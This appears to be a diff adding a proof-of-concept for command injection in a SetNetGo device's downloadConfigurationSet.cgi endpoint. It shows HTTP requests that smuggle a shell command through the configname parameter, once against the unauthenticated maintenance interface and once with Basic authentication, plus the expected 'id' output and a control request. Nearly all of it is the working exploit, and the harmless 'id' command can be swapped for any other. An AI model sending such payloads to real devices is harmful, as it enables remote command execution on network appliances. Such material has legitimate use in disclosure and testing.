@@ -1,0 +1,21 @@
+GET /cgi-bin/downloadConfigurationSet.cgi?configname=x%3Bid%3By HTTP/1.1
+Host: <host>
+
+[Note] The request above is unauthenticated and applies to the maintenance Ethernet
+interface, which SetNetGo exposes without a password by design.
+
+[Step 2] Same payload against a password protected management interface:
+
+GET /cgi-bin/downloadConfigurationSet.cgi?configname=x%3Bid%3By HTTP/1.1
+Host: <host>
+Authorization: Basic <base64(user:password)>
+
+Expected: HTTP/1.1 200 OK, body contains the output of `id`, e.g.
+          uid=33(www-data) gid=33(www-data) groups=33(www-data),1004(postgres)
+          followed by: Content-Disposition: attachment; filename=x;id;y.tgz
+
+[Step 3] Control with an ordinary name (no command output):
+
+GET /cgi-bin/downloadConfigurationSet.cgi?configname=snapshot HTTP/1.1
+Host: <host>
+Authorization: Basic <base64(user:password)>
